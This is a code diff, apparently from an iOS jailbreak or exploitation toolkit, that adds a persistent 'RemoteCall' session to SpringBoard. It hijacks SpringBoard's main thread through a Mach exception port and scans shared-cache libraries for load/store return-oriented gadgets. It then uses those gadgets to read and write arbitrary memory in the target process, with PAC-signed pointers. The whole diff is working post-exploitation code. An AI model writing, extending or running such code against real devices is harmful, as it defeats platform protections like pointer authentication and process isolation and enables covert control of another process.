@@ -9,11 +9,13 @@
 #import <mach/mach_port.h>
 #import <mach/task_info.h>
 #import <mach-o/dyld.h>
+#import <mach-o/loader.h>
 #import <objc/runtime.h>
 #import <pthread.h>
 #import <stdarg.h>
 #import <stdatomic.h>
 #import <signal.h>
+#import <string.h>
 #import <sys/proc.h>
 #import <sys/sysctl.h>
 #import <sys/ucontext.h>
@@ -8952,6 +8954,590 @@ static BOOL RCDuoRemoteMessage(
         [NSString stringWithFormat:@"objc:%s", selector]);
 }
 
+/* -------------------------------------------------------------------------
+ * Persistent RemoteCall session + remote user-memory gadgets.
+ *
+ * The session keeps SpringBoard's head thread parked on the 0x401 return
+ * sentinel between calls. Each dispatch clears TH_IN_MACH_EXCEPTION, replies
+ * with one function call, and waits for the next 0x401 fault. Remote memory
+ * is implemented by translating shared-cache load/store gadgets to the
+ * target and executing them on that same parked thread.
+ *
+ * The gadget finder decodes ldr/ldp and str/stp runs ending in a plain ret
+ * from the local shared-cache images. The widest run found is preferred so
+ * one dispatch moves several registers at once (typically 4-6 qwords); a
+ * single-slot run is kept for tails and unaligned read-modify-write spans.
+ * ---------------------------------------------------------------------- */
+
+enum {
+    RCDuoMemGadgetMaxSlots = 8,
+    RCDuoMemGadgetMaxInsns = 4,
+};
+
+typedef struct {
+    uint8_t reg;
+    int32_t offset;
+} RCDuoMemSlot;
+
+typedef struct {
+    BOOL valid;
+    BOOL isLoad;
+    uint64_t localAddress;
+    uint8_t baseReg;
+    uint8_t slotCount;
+    RCDuoMemSlot slots[RCDuoMemGadgetMaxSlots];
+    int32_t minOffset;
+    int32_t maxOffset;
+} RCDuoMemGadget;
+
+typedef struct {
+    BOOL isLoad;
+    uint8_t baseReg;
+    uint8_t regCount;
+    uint8_t regs[2];
+    int32_t offsets[2];
+} RCDuoMemInsn;
+
+struct RCDuoRemoteSession {
+    RCDuoPACSigner *signer;
+    uint64_t targetThread;
+    uint64_t targetOriginalOptions;
+    mach_port_t exceptionPort;
+    RCDuoExceptionMessage pending;
+    BOOL pendingActive;
+    BOOL failed;
+    uint64_t objcMsgSend;
+    pid_t targetPID;
+    uint32_t callCount;
+    RCDuoMemGadget loadGadget;
+    RCDuoMemGadget storeGadget;
+    RCDuoMemGadget singleLoadGadget;
+    RCDuoMemGadget singleStoreGadget;
+    BOOL gadgetsResolved;
+};
+
+static pthread_mutex_t gRCGadgetLock = PTHREAD_MUTEX_INITIALIZER;
+static BOOL gRCGadgetsResolved;
+static uint32_t gRCGadgetScanTries;
+static RCDuoMemGadget gRCLoadGadget;
+static RCDuoMemGadget gRCStoreGadget;
+static RCDuoMemGadget gRCSingleLoadGadget;
+static RCDuoMemGadget gRCSingleStoreGadget;
+
+static BOOL RCDuoMemRegAllowed(unsigned reg) {
+    return reg <= 7 || (reg >= 19 && reg <= 28);
+}
+
+static BOOL RCDuoDecodeMemInsn(uint32_t insn, RCDuoMemInsn *out) {
+    uint32_t op = insn & 0xFFC00000u;
+    if (op == 0xF9400000u || op == 0xF9000000u) {
+        out->isLoad = (op == 0xF9400000u);
+        out->baseReg = (uint8_t)((insn >> 5) & 31);
+        out->regCount = 1;
+        out->regs[0] = (uint8_t)(insn & 31);
+        out->offsets[0] = (int32_t)(((insn >> 10) & 0xfff) * 8);
+        return YES;
+    }
+    if (op == 0xA9400000u || op == 0xA9000000u) {
+        out->isLoad = (op == 0xA9400000u);
+        out->baseReg = (uint8_t)((insn >> 5) & 31);
+        out->regCount = 2;
+        out->regs[0] = (uint8_t)(insn & 31);
+        out->regs[1] = (uint8_t)((insn >> 10) & 31);
+        int32_t imm = (int32_t)((insn >> 15) & 0x7f);
+        if (imm & 0x40) imm -= 0x80;
+        int32_t offset = imm * 8;
+        out->offsets[0] = offset;
+        out->offsets[1] = offset + 8;
+        return YES;
+    }
+    return NO;
+}
+
+static BOOL RCDuoBuildMemGadget(const RCDuoMemInsn *insns, int count,
+                                uint64_t localAddress,
+                                RCDuoMemGadget *out) {
+    if (count <= 0 || count > RCDuoMemGadgetMaxInsns) return NO;
+    BOOL isLoad = insns[0].isLoad;
+    uint8_t baseReg = insns[0].baseReg;
+    if (!RCDuoMemRegAllowed(baseReg)) return NO;
+    RCDuoMemSlot slots[RCDuoMemGadgetMaxSlots];
+    int slotCount = 0;
+    for (int i = 0; i < count; ++i) {
+        const RCDuoMemInsn *insn = &insns[i];
+        if (insn->isLoad != isLoad || insn->baseReg != baseReg) return NO;
+        for (int j = 0; j < insn->regCount; ++j) {
+            uint8_t reg = insn->regs[j];
+            if (!RCDuoMemRegAllowed(reg) ||
+                slotCount >= RCDuoMemGadgetMaxSlots) return NO;
+            if (reg == baseReg) {
+                /* Only a lone ldr xN,[xN] may reuse the base register. */
+                if (!isLoad || count != 1 || insn->regCount != 1) return NO;
+            }
+            slots[slotCount].reg = reg;
+            slots[slotCount].offset = insn->offsets[j];
+            ++slotCount;
+        }
+    }
+    for (int i = 0; i < slotCount; ++i) {
+        for (int j = i + 1; j < slotCount; ++j) {
+            if (slots[i].reg == slots[j].reg ||
+                slots[i].offset == slots[j].offset) return NO;
+        }
+    }
+    for (int i = 0; i < slotCount; ++i) {
+        for (int j = i + 1; j < slotCount; ++j) {
+            if (slots[j].offset < slots[i].offset) {
+                RCDuoMemSlot swap = slots[i];
+                slots[i] = slots[j];
+                slots[j] = swap;
+            }
+        }
+    }
+    for (int i = 1; i < slotCount; ++i) {
+        if (slots[i].offset != slots[0].offset + i * 8) return NO;
+    }
+    memset(out, 0, sizeof(*out));
+    out->valid = YES;
+    out->isLoad = isLoad;
+    out->localAddress = localAddress;
+    out->baseReg = baseReg;
+    out->slotCount = (uint8_t)slotCount;
+    memcpy(out->slots, slots, sizeof(RCDuoMemSlot) * (size_t)slotCount);
+    out->minOffset = slots[0].offset;
+    out->maxOffset = slots[slotCount - 1].offset;
+    return YES;
+}
+
+static void RCDuoConsiderMemGadget(RCDuoPACSigner *signer,
+                                   const RCDuoMemInsn *insns, int count,
+                                   uint64_t localAddress) {
+    RCDuoMemGadget gadget;
+    if (!RCDuoBuildMemGadget(insns, count, localAddress, &gadget)) return;
+    uint64_t translated = 0;
+    if (!RCDuoTranslateSharedCacheAddress(
+            signer, localAddress, YES, &translated, NULL,
+            @"memory gadget")) return;
+    RCDuoMemGadget *best = gadget.isLoad ? &gRCLoadGadget : &gRCStoreGadget;
+    RCDuoMemGadget *single = gadget.isLoad ?
+        &gRCSingleLoadGadget : &gRCSingleStoreGadget;
+    if (!best->valid || gadget.slotCount > best->slotCount) *best = gadget;
+    if (gadget.slotCount == 1 && !single->valid) *single = gadget;
+}
+
+static void RCDuoScanSharedCacheGadgets(RCDuoPACSigner *signer) {
+    static const char *const kExtraImages[] = {
+        "/System/Library/Frameworks/SwiftUI.framework/SwiftUI",
+        "/System/Library/Frameworks/SwiftUICore.framework/SwiftUICore",
+        "/System/Library/Frameworks/UIKit.framework/UIKit",
+        "/System/Library/Frameworks/QuartzCore.framework/QuartzCore",
+        "/System/Library/Frameworks/CoreGraphics.framework/CoreGraphics",
+        "/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation",
+        "/usr/lib/libc++.1.dylib",
+        "/usr/lib/libicucore.A.dylib",
+        "/usr/lib/libsqlite3.dylib",
+    };
+    for (size_t index = 0;
+         index < sizeof(kExtraImages) / sizeof(kExtraImages[0]); ++index) {
+        dlopen(kExtraImages[index], RTLD_NOW | RTLD_LOCAL);
+    }
+    uint64_t localSlide = signer->localSharedCacheSlide;
+    uint32_t imageCount = _dyld_image_count();
+    for (uint32_t image = 0; image < imageCount; ++image) {
+        const struct mach_header_64 *mh =
+            (const struct mach_header_64 *)_dyld_get_image_header(image);
+        if (!mh || mh->magic != MH_MAGIC_64 ||
+            (mh->cputype & ~CPU_SUBTYPE_MASK) != CPU_TYPE_ARM64) continue;
+        intptr_t slide = _dyld_get_image_vmaddr_slide(image);
+        if (slide <= 0 || (uint64_t)slide != localSlide) continue;
+        const uint8_t *commands = (const uint8_t *)(mh + 1);
+        const uint8_t *commandsEnd = commands + mh->sizeofcmds;
+        const uint8_t *cursor = commands;
+        for (uint32_t commandIndex = 0;
+             commandIndex < mh->ncmds; ++commandIndex) {
+            if (cursor + sizeof(struct load_command) > commandsEnd) break;
+            const struct load_command *lc =
+                (const struct load_command *)cursor;
+            if (lc->cmdsize < sizeof(struct load_command) ||
+                cursor + lc->cmdsize > commandsEnd) break;
+            if (lc->cmd == LC_SEGMENT_64) {
+                const struct segment_command_64 *seg =
+                    (const struct segment_command_64 *)lc;
+                if ((seg->initprot & VM_PROT_EXECUTE) &&
+                    (seg->initprot & VM_PROT_READ) &&
+                    seg->filesize >= sizeof(uint32_t) * 2) {
+                    uint64_t runtimeAddress =
+                        (uint64_t)slide + seg->vmaddr;
+                    const uint32_t *words =
+                        (const uint32_t *)(uintptr_t)runtimeAddress;
+                    if (!words) {
+                        cursor += lc->cmdsize;
+                        continue;
+                    }
+                    size_t length = (size_t)seg->filesize;
+                    if (length > (size_t)UINT32_MAX) length = UINT32_MAX;
+                    size_t wordCount = length / sizeof(uint32_t);
+                    for (size_t wordIndex = 1;
+                         wordIndex < wordCount; ++wordIndex) {
+                        if (words[wordIndex] != 0xd65f03c0u) continue;
+                        RCDuoMemInsn raw[RCDuoMemGadgetMaxInsns];
+                        int rawCount = 0;
+                        for (int back = 1;
+                             back <= RCDuoMemGadgetMaxInsns; ++back) {
+                            if (wordIndex < (size_t)back) break;
+                            RCDuoMemInsn decoded;
+                            if (!RCDuoDecodeMemInsn(
+                                    words[wordIndex - (size_t)back],
+                                    &decoded)) break;
+                            if (rawCount > 0 &&
+                                (decoded.isLoad != raw[0].isLoad ||
+                                 decoded.baseReg != raw[0].baseReg)) break;
+                            raw[rawCount++] = decoded;
+                            RCDuoMemInsn ordered[RCDuoMemGadgetMaxInsns];
+                            for (int k = 0; k < rawCount; ++k) {
+                                ordered[k] = raw[rawCount - 1 - k];
+                            }
+                            RCDuoConsiderMemGadget(
+                                signer, ordered, rawCount,
+                                (uint64_t)(uintptr_t)
+                                    &words[wordIndex - (size_t)rawCount]);
+                        }
+                    }
+                }
+            }
+            cursor += lc->cmdsize;
+        }
+    }
+}
+
+static BOOL RCDuoResolveSharedCacheGadgetsLocked(RCDuoPACSigner *signer) {
+    if (!gRCGadgetsResolved && gRCGadgetScanTries < 3) {
+        ++gRCGadgetScanTries;
+        memset(&gRCLoadGadget, 0, sizeof(gRCLoadGadget));
+        memset(&gRCStoreGadget, 0, sizeof(gRCStoreGadget));
+        memset(&gRCSingleLoadGadget, 0, sizeof(gRCSingleLoadGadget));
+        memset(&gRCSingleStoreGadget, 0, sizeof(gRCSingleStoreGadget));
+        RCDuoScanSharedCacheGadgets(signer);
+        gRCGadgetsResolved = gRCLoadGadget.valid && gRCStoreGadget.valid &&
+            gRCSingleLoadGadget.valid && gRCSingleStoreGadget.valid;
+        RCLog(NULL,
+              @"RC DUO GADGETS resolved=%d load=%u store=%u single_load=%u single_store=%u",
+              gRCGadgetsResolved, gRCLoadGadget.slotCount,
+              gRCStoreGadget.slotCount, gRCSingleLoadGadget.slotCount,
+              gRCSingleStoreGadget.slotCount);
+    }
+    return gRCGadgetsResolved;
+}
+
+/* Resolve the memory gadgets before the target thread is parked. Scanning
+ * the local shared-cache images needs no remote execution, so doing it here
+ * keeps the SpringBoard main thread parked only for the actual tweak calls. */
+static BOOL RCDuoPrepareSharedCacheGadgets(RCDuoPACSigner *signer,
+                                          krw_log_block_t logger,
+                                          NSError **error) {
+    if (!signer) {
+        if (error) *error = RCError(173,
+            @"shared-cache memory gadget signer was missing");
+        return NO;
+    }
+    pthread_mutex_lock(&gRCGadgetLock);
+    BOOL ready = RCDuoResolveSharedCacheGadgetsLocked(signer);
+    pthread_mutex_unlock(&gRCGadgetLock);
+    if (!ready) {
+        RCLog(logger,
+              @"RC DUO GADGETS unavailable attempts=%u", gRCGadgetScanTries);
+        if (error) *error = RCError(173,
+            @"shared-cache multi-register memory gadgets not found");
+        return NO;
+    }
+    return YES;
+}
+
+static BOOL RCDuoSessionResolveGadgets(RCDuoRemoteSession *session,
+                                       NSError **error) {
+    if (session->gadgetsResolved) return YES;
+    pthread_mutex_lock(&gRCGadgetLock);
+    BOOL ready = RCDuoResolveSharedCacheGadgetsLocked(session->signer);
+    RCDuoMemGadget loadGadget = gRCLoadGadget;
+    RCDuoMemGadget storeGadget = gRCStoreGadget;
+    RCDuoMemGadget singleLoad = gRCSingleLoadGadget;
+    RCDuoMemGadget singleStore = gRCSingleStoreGadget;
+    pthread_mutex_unlock(&gRCGadgetLock);
+    if (!ready) {
+        if (error) *error = RCError(173,
+            @"shared-cache multi-register memory gadgets not found");
+        return NO;
+    }
+    session->loadGadget = loadGadget;
+    session->storeGadget = storeGadget;
+    session->singleLoadGadget = singleLoad;
+    session->singleStoreGadget = singleStore;
+    session->gadgetsResolved = YES;
+    return YES;
+}
+
+BOOL RCDuoRemoteSessionDispatch(
+    RCDuoRemoteSession *session, uint64_t localFunction,
+    const uint64_t *arguments, NSUInteger argumentCount,
+    const uint64_t *calleeSaved, NSUInteger calleeSavedCount,
+    uint64_t *result, NSError **error) {
+    if (!session || !session->pendingActive || session->failed) {
+        if (error) *error = RCError(172,
+            session && session->failed ?
+                @"remote session failed and cannot continue" :
+                @"remote session has no parked target thread");
+        return NO;
+    }
+    if (!localFunction || argumentCount > 8 || calleeSavedCount > 10 ||
+        (argumentCount && !arguments) ||
+        (calleeSavedCount && !calleeSaved)) {
+        if (error) *error = RCError(160,
+            @"invalid persistent remote dispatch arguments");
+        return NO;
+    }
+    NSString *label = [NSString stringWithFormat:@"session-%u",
+        ++session->callCount];
+    NSError *dispatchError = nil;
+    BOOL ok = RCDuoRemoteDispatch(
+        session->signer, session->targetThread,
+        session->targetOriginalOptions, session->exceptionPort,
+        &session->pending, &session->pendingActive, localFunction,
+        arguments, argumentCount, calleeSaved, calleeSavedCount,
+        result, NULL, &dispatchError, label);
+    if (!ok) {
+        /* Once a dispatch fails the parked state is no longer provably
+         * canonical (a remote call may have faulted before reaching 0x401),
+         * so the session must not issue any further calls. The outer
+         * RemoteCall cleanup still restores whatever pending state exists. */
+        session->failed = YES;
+        if (error) *error = dispatchError ?: RCError(161,
+            @"persistent remote dispatch failed");
+        return NO;
+    }
+    return YES;
+}
+
+static BOOL RCDuoGadgetBaseForAddress(const RCDuoMemGadget *gadget,
+                                      uint64_t address,
+                                      uint64_t *baseOut) {
+    if (gadget->minOffset >= 0) {
+        uint64_t offset = (uint64_t)gadget->minOffset;
+        if (address < offset) return NO;
+        *baseOut = address - offset;
+    } else {
+        uint64_t offset = (uint64_t)(-(int64_t)gadget->minOffset);
+        if (address > UINT64_MAX - offset) return NO;
+        *baseOut = address + offset;
+    }
+    return YES;
+}
+
+static BOOL RCDuoSessionRunGadget(RCDuoRemoteSession *session,
+                                  const RCDuoMemGadget *gadget,
+                                  uint64_t baseValue,
+                                  const uint64_t *slotValues,
+                                  uint64_t *slotResults,
+                                  NSError **error) {
+    uint64_t arguments[8] = {0};
+    uint64_t calleeSaved[10] = {0};
+    if (gadget->baseReg < 8) {
+        arguments[gadget->baseReg] = baseValue;
+    } else {
+        calleeSaved[gadget->baseReg - 19] = baseValue;
+    }
+    if (!gadget->isLoad && slotValues) {
+        for (uint8_t index = 0; index < gadget->slotCount; ++index) {
+            uint8_t reg = gadget->slots[index].reg;
+            if (reg < 8) arguments[reg] = slotValues[index];
+            else calleeSaved[reg - 19] = slotValues[index];
+        }
+    }
+    if (!RCDuoRemoteSessionDispatch(
+            session, gadget->localAddress, arguments, 8,
+            calleeSaved, 10, NULL, error)) return NO;
+    if (gadget->isLoad && slotResults) {
+        for (uint8_t index = 0; index < gadget->slotCount; ++index) {
+            slotResults[index] =
+                session->pending.state.x[gadget->slots[index].reg];
+        }
+    }
+    return YES;
+}
+
+static BOOL RCDuoSessionReadQwordGadget(RCDuoRemoteSession *session,
+                                        const RCDuoMemGadget *gadget,
+                                        uint64_t address, uint64_t *value,
+                                        NSError **error) {
+    uint64_t base = 0;
+    if (!gadget->valid || gadget->slotCount != 1 ||
+        !RCDuoGadgetBaseForAddress(gadget, address, &base)) {
+        if (error) *error = RCError(174,
+            @"remote memory read gadget unavailable for address");
+        return NO;
+    }
+    uint64_t result = 0;
+    if (!RCDuoSessionRunGadget(session, gadget, base, NULL,
+                               &result, error)) return NO;
+    if (value) *value = result;
+    return YES;
+}
+
+static BOOL RCDuoSessionWriteQwordGadget(RCDuoRemoteSession *session,
+                                         const RCDuoMemGadget *gadget,
+                                         uint64_t address, uint64_t value,
+                                         NSError **error) {
+    uint64_t base = 0;
+    if (!gadget->valid || gadget->slotCount != 1 ||
+        !RCDuoGadgetBaseForAddress(gadget, address, &base)) {
+        if (error) *error = RCError(175,
+            @"remote memory write gadget unavailable for address");
+        return NO;
+    }
+    return RCDuoSessionRunGadget(session, gadget, base, &value,
+                                 NULL, error);
+}
+
+BOOL RCDuoRemoteSessionReadMemory(RCDuoRemoteSession *session,
+                                  uint64_t address, void *output,
+                                  size_t size, NSError **error) {
+    if (!address || !output || size == 0 ||
+        address > kDuoUserVAMask || size > kDuoUserVAMask - address) {
+        if (error) *error = RCError(174,
+            @"invalid remote memory read range");
+        return NO;
+    }
+    if (!session || !session->pendingActive || session->failed) {
+        if (error) *error = RCError(172,
+            @"remote memory read requested without an active session");
+        return NO;
+    }
+    if (!RCDuoSessionResolveGadgets(session, error)) return NO;
+    uint8_t *destination = output;
+    uint64_t end = address + size;
+    uint64_t current = address & ~7ULL;
+    const RCDuoMemGadget *multi = &session->loadGadget;
+    if (multi->valid && multi->slotCount >= 2) {
+        uint64_t span = (uint64_t)multi->slotCount * 8;
+        while (current < end && end - current >= span) {
+            uint64_t base = 0;
+            if (!RCDuoGadgetBaseForAddress(multi, current, &base)) break;
+            uint64_t values[RCDuoMemGadgetMaxSlots] = {0};
+            if (!RCDuoSessionRunGadget(session, multi, base, NULL,
+                                       values, error)) return NO;
+            for (uint8_t index = 0; index < multi->slotCount; ++index) {
+                uint64_t slotAddress = current + (uint64_t)index * 8;
+                size_t start = (size_t)(slotAddress < address ?
+                    address - slotAddress : 0);
+                size_t stop = (size_t)(end < slotAddress + 8 ?
+                    end - slotAddress : 8);
+                if (stop > start) {
+                    memcpy(destination + (slotAddress + start - address),
+                           ((const uint8_t *)&values[index]) + start,
+                           stop - start);
+                }
+            }
+            if (current > UINT64_MAX - span) break;
+            current += span;
+        }
+    }
+    while (current < end) {
+        uint64_t qword = 0;
+        if (!RCDuoSessionReadQwordGadget(
+                session, &session->singleLoadGadget, current,
+                &qword, error)) return NO;
+        size_t start = (size_t)(current < address ? address - current : 0);
+        size_t stop = (size_t)(end < current + 8 ? end - current : 8);
+        if (stop > start) {
+            memcpy(destination + (current + start - address),
+                   ((const uint8_t *)&qword) + start, stop - start);
+        }
+        if (current > UINT64_MAX - 8) break;
+        current += 8;
+    }
+    return YES;
+}
+
+BOOL RCDuoRemoteSessionWriteMemory(RCDuoRemoteSession *session,
+                                   uint64_t address, const void *input,
+                                   size_t size, NSError **error) {
+    if (!address || !input || size == 0 ||
+        address > kDuoUserVAMask || size > kDuoUserVAMask - address) {
+        if (error) *error = RCError(175,
+            @"invalid remote memory write range");
+        return NO;
+    }
+    if (!session || !session->pendingActive || session->failed) {
+        if (error) *error = RCError(172,
+            @"remote memory write requested without an active session");
+        return NO;
+    }
+    if (!RCDuoSessionResolveGadgets(session, error)) return NO;
+    const uint8_t *source = input;
+    uint64_t end = address + size;
+    uint64_t current = address;
+    const RCDuoMemGadget *single = &session->singleStoreGadget;
+    const RCDuoMemGadget *singleLoad = &session->singleLoadGadget;
+
+    /* Partial first qword: preserve the untouched neighbours. */
+    if ((current & 7ULL) != 0) {
+        uint64_t aligned = current & ~7ULL;
+        uint64_t chunkEnd = aligned + 8 < end ? aligned + 8 : end;
+        uint64_t qword = 0;
+        if (!RCDuoSessionReadQwordGadget(session, singleLoad, aligned,
+                                         &qword, error)) return NO;
+        size_t start = (size_t)(address - aligned);
+        size_t stop = (size_t)(chunkEnd - aligned);
+        memcpy(((uint8_t *)&qword) + start, source, stop - start);
+        if (!RCDuoSessionWriteQwordGadget(session, single, aligned,
+                                          qword, error)) return NO;
+        current = chunkEnd;
+    }
+
+    const RCDuoMemGadget *multi = &session->storeGadget;
+    if (multi->valid && multi->slotCount >= 2) {
+        uint64_t span = (uint64_t)multi->slotCount * 8;
+        while (current < end && end - current >= span) {
+            uint64_t base = 0;
+            if (!RCDuoGadgetBaseForAddress(multi, current, &base)) break;
+            uint64_t values[RCDuoMemGadgetMaxSlots] = {0};
+            for (uint8_t index = 0; index < multi->slotCount; ++index) {
+                memcpy(&values[index],
+                       source + (current + (uint64_t)index * 8 - address),
+                       8);
+            }
+            if (!RCDuoSessionRunGadget(session, multi, base, values,
+                                       NULL, error)) return NO;
+            if (current > UINT64_MAX - span) break;
+            current += span;
+        }
+    }
+
+    while (current < end) {
+        uint64_t aligned = current & ~7ULL;
+        uint64_t chunkEnd = aligned + 8 < end ? aligned + 8 : end;
+        uint64_t qword = 0;
+        if (aligned >= address && chunkEnd == aligned + 8) {
+            memcpy(&qword, source + (aligned - address), 8);
+        } else {
+            if (!RCDuoSessionReadQwordGadget(session, singleLoad, aligned,
+                                             &qword, error)) return NO;
+            size_t start = (size_t)(aligned < address ?
+                address - aligned : 0);
+            size_t stop = (size_t)(chunkEnd - aligned);
+            memcpy(((uint8_t *)&qword) + start,
+                   source + (aligned + start - address), stop - start);
+        }
+        if (!RCDuoSessionWriteQwordGadget(session, single, aligned,
+                                          qword, error)) return NO;
+        current = chunkEnd;
+    }
+    return YES;
+}
+
+pid_t RCDuoRemoteSessionTargetPID(RCDuoRemoteSession *session) {
+    return session ? session->targetPID : 0;
+}
+
 static BOOL RCDuoRemotePhasePause(
     RCDuoPACSigner *signer, uint64_t targetThread,
     uint64_t targetOriginalOptions, mach_port_t exceptionPort,
@@ -9405,6 +9991,8 @@ static BOOL RCDuoRunOverlay(
 
 static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
                                void (^progress)(NSInteger),
+                               BOOL (^sessionBody)(
+                                   RCDuoRemoteSession *, NSError **),
                                pid_t *remotePID, krw_log_block_t logger,
                                NSError **error) {
     if (!krw_duo_remotecall_milestone_is_supported()) {
@@ -9711,6 +10299,11 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
               pacSigner.kernelThread, selfSharedCacheSlide,
               targetSharedCacheSlide, targetGetpid);
     }
+    if (sessionBody &&
+        !RCDuoPrepareSharedCacheGadgets(&pacSigner, logger,
+                                        &operationError)) {
+        goto cleanup;
+    }
     if (localPACAvailable &&
         [NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-worker-getpid-preflight"]) {
@@ -9907,6 +10500,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
 
     BOOL pendingActive = YES;
     BOOL overlayPassed = !runOverlay;
+    BOOL sessionPassed = (sessionBody == nil);
     RCDuoThreadState phaseOriginalState = firstException.state;
     if (runOverlay && validReturnTrap && observedPID == springBoardPID) {
         overlayPassed = RCDuoRunOverlay(
@@ -9914,6 +10508,38 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             &returnException, &pendingActive, progress, logger,
             &operationError);
     } else if (runOverlay && !operationError) {
+        operationError = RCError(46, [NSString stringWithFormat:
+            @"remote getpid preflight returned %d, expected %d",
+            observedPID, springBoardPID]);
+    } else if (sessionBody && validReturnTrap &&
+               observedPID == springBoardPID) {
+        RCDuoRemoteSession session = {0};
+        session.signer = &pacSigner;
+        session.targetThread = targetThread;
+        session.targetOriginalOptions = targetOriginalOptions;
+        session.exceptionPort = exceptionPort;
+        session.pending = returnException;
+        session.pendingActive = pendingActive;
+        session.objcMsgSend =
+            (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
+        session.targetPID = observedPID;
+        NSError *bodyError = nil;
+        BOOL bodyOK = sessionBody(&session, &bodyError);
+        returnException = session.pending;
+        pendingActive = session.pendingActive;
+        sessionPassed = bodyOK && pendingActive;
+        if (!bodyOK && !operationError) {
+            operationError = bodyError ?: RCError(171,
+                @"persistent RemoteCall session body failed");
+        } else if (bodyOK && !pendingActive && !operationError) {
+            operationError = RCError(171,
+                @"persistent RemoteCall session lost its parked thread");
+        }
+        RCLog(logger,
+            @"RC DUO SESSION done ok=%d calls=%u pending=%d error=%@",
+            sessionPassed, session.callCount, pendingActive,
+            operationError.localizedDescription ?: @"none");
+    } else if (sessionBody && !operationError) {
         operationError = RCError(46, [NSString stringWithFormat:
             @"remote getpid preflight returned %d, expected %d",
             observedPID, springBoardPID]);
@@ -10007,10 +10633,18 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             operationError = RCError(167, @"Duo RemoteCall overlay failed");
         goto cleanup;
     }
+    if (sessionBody && !sessionPassed) {
+        if (!operationError)
+            operationError = RCError(171,
+                @"persistent RemoteCall session failed");
+        goto cleanup;
+    }
     if (remotePID) *remotePID = observedPID;
     RCLog(logger,
         @"RC DUO PASS function=%@ pid=%d thread=0x%016llx restore=state,fields,task-guard handler=retained replaceable_same_boot=1",
-        runOverlay ? @"remote-call" : @"getpid", observedPID, targetThread);
+        runOverlay ? @"remote-call" :
+            (sessionBody ? @"session" : @"getpid"),
+        observedPID, targetThread);
     success = YES;
 
 cleanup:
@@ -10170,10 +10804,21 @@ cleanup:
 
 BOOL krw_duo_remotecall_getpid(pid_t *remotePID, krw_log_block_t logger,
                                NSError **error) {
-    return RCRunDuoRemoteCall(NO, nil, remotePID, logger, error);
+    return RCRunDuoRemoteCall(NO, nil, nil, remotePID, logger, error);
 }
 
 BOOL krw_duo_remote_call(void (^progress)(NSInteger),
                          krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(YES, progress, NULL, logger, error);
+    return RCRunDuoRemoteCall(YES, progress, nil, NULL, logger, error);
+}
+
+BOOL krw_duo_remote_session_run(
+    BOOL (^body)(RCDuoRemoteSession *session, NSError **error),
+    krw_log_block_t logger, NSError **error) {
+    if (!body) {
+        if (error) *error = RCError(172,
+            @"persistent RemoteCall session body was nil");
+        return NO;
+    }
+    return RCRunDuoRemoteCall(NO, nil, body, NULL, logger, error);
 }
